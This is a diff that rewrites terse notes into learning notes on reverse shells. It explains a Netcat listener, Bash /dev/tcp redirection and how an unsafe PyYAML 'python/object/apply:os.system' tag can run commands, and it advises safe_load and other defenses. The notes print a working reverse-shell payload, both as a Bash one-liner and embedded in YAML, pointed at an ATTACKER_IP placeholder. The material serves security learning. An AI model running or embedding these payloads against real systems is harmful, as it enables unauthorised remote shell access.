@@ -1,13 +1,150 @@
-python server yamal inputfield reverse shell 
+# Reverse Shell — Learning Notes
 
-!!python/object/apply:os.system
-["bash -c 'bash -i >& /dev/tcp/{attacker ip}/4444{listner port on attacker machine} 0>&1'"]
+**Purpose:** Understand what a reverse shell is, how the Bash example works, how to start a Netcat listener in an authorised lab, and why unsafe YAML deserialization can trigger command execution.
 
+> Use reverse-shell examples only on systems you own or have explicit permission to test, such as your TryHackMe VPN lab. This note is a learning reference, not evidence that the same payload was used in any particular room.
 
-listner 
+## 1. What is a reverse shell?
+
+A shell is a command-line interface to an operating system.
+
+In a reverse shell, the machine running the payload (the target) initiates an outbound connection to the tester's listening machine. Once connected, the tester can interact with the shell through that connection.
+
+- **Reverse shell:** Target initiates the connection to the tester.
+- **Bind shell:** Target opens a listening port, and the tester connects to it.
+
+A reverse shell is often used in labs because outbound connections may be allowed even when inbound connections to the target are blocked. Network egress controls can still prevent it.
+
+## 2. Listener side: Netcat
+
+On the authorised tester machine, start a listener on a port you choose:
+
+```bash
 nc -lvnp 4444
+```
 
--l – Listen for incoming connections.
--v – Verbose output.
--n – No DNS resolution.
--p 4444 – Listen on port 4444.
+Options:
+
+| Option | Meaning |
+|---|---|
+| `-l` | Listen for an incoming connection |
+| `-v` | Verbose output |
+| `-n` | Do not resolve names with DNS |
+| `-p 4444` | Use local port 4444 |
+
+The listener must be running before the target attempts to connect. The target must be able to reach the tester's IP address and port. In a TryHackMe VPN lab, use the reachable VPN-side address of your tester machine, not an arbitrary public or LAN address.
+
+## 3. Bash reverse-shell example
+
+A commonly seen Bash pattern is:
+
+```bash
+bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1
+```
+
+Replace `ATTACKER_IP` with the authorised lab listener's reachable IP. The port here is `4444`; it must be one numeric port, not an extra placeholder appended to it.
+
+### Break it down
+
+1. `bash -i`: Starts Bash in interactive mode.
+2. `/dev/tcp/ATTACKER_IP/4444`: A Bash special redirection target. Bash attempts to open a TCP connection to that host and port. It is not a normal file stored on disk.
+3. `>&`: Redirects standard output (file descriptor 1) and standard error (file descriptor 2) to the same destination.
+4. `0>&1`: Redirects standard input (file descriptor 0) to the same destination as file descriptor 1.
+
+The result is that shell input and output are carried over the TCP connection.
+
+## 4. File descriptors
+
+Unix processes conventionally start with three standard file descriptors:
+
+| Number | Name | Meaning |
+|---|---|---|
+| `0` | stdin | Standard input — data the process reads |
+| `1` | stdout | Standard output — normal command output |
+| `2` | stderr | Standard error — error messages |
+
+Think of them as three channels attached to a process. Shell redirection changes where those channels read from or write to.
+
+### What does `0>&1` mean?
+
+It duplicates the current destination of file descriptor 1 onto file descriptor 0. In this example, stdout has already been redirected to the TCP connection, so stdin is pointed at that same connection too.
+
+## 5. How the YAML/Python example relates
+
+The earlier example used this Python-specific YAML tag:
+
+```yaml
+!!python/object/apply:os.system
+- "bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'"
+```
+
+Conceptual breakdown:
+
+- `!!python/object/apply:os.system`: A PyYAML Python-specific tag that can request a function call during deserialization when an unsafe loader is used.
+- The YAML sequence item is the argument passed to the constructor/function.
+- `os.system(...)`: Asks the operating system to execute the supplied command string through a shell.
+- `bash -c '...'`: Starts Bash and asks it to execute the command string inside the quotes.
+- The inner Bash command is the reverse-shell pattern explained above.
+
+**Important distinction:** YAML is the delivery/serialization format in this example. The unsafe Python YAML loader is what can turn the YAML tag into a function call. The shell command is what that function is asked to execute. Merely viewing YAML or using a safe loader does not execute this tag.
+
+## 6. Why the original placeholder was incorrect
+
+The earlier draft contained a fragment similar to:
+
+```text
+/dev/tcp/{attacker ip}/4444{listener port on attacker machine}
+```
+
+That is not a valid host-and-port format: the port must be one numeric value. Use a clear host placeholder and a single port, such as:
+
+```text
+/dev/tcp/ATTACKER_IP/4444
+```
+
+Do not combine explanatory placeholder text with the actual port.
+
+## 7. Safer YAML handling
+
+Do not deserialize untrusted YAML using unsafe Python object constructors. With PyYAML, use:
+
+```python
+import yaml
+
+data = yaml.safe_load(untrusted_yaml_text)
+```
+
+`safe_load` supports ordinary YAML data types without constructing arbitrary Python objects through tags such as the one above.
+
+Other defensive measures:
+
+- Run applications with least privilege.
+- Keep dependencies patched.
+- Avoid passing untrusted input to shell commands.
+- Restrict unnecessary outbound network connections.
+- Monitor web applications for unexpected child processes and network connections.
+- Treat environment variables and command-line arguments carefully; neither is automatically a secure secret store.
+
+## 8. Troubleshooting checklist for an authorised lab
+
+If a lab callback does not arrive, verify the basics rather than assuming the payload ran:
+
+1. Is the listener running on the expected port?
+2. Is the target using the correct reachable tester IP?
+3. Is the port number exactly the same on both sides?
+4. Are the target and tester connected to the same lab network/VPN path?
+5. Does the application actually process the YAML using an unsafe loader?
+6. Did the application return an error before the command could run?
+7. Are host firewall rules or network egress controls blocking the connection?
+
+A listener waiting without a connection does not prove that the payload executed.
+
+## 9. Key takeaways
+
+- A reverse shell is an outbound connection from the target to the tester.
+- Netcat `nc -lvnp 4444` waits for an incoming TCP connection on port 4444.
+- Bash `/dev/tcp/host/port` can open a TCP connection through redirection.
+- File descriptors 0, 1 and 2 represent stdin, stdout and stderr.
+- `>&` redirects output and errors; `0>&1` points input at stdout's destination.
+- Unsafe YAML deserialization can lead to code execution; use `yaml.safe_load()` for untrusted YAML.
+- The YAML/Python example is a separate concept and should not be attributed to a room unless the exploit path has been verified.
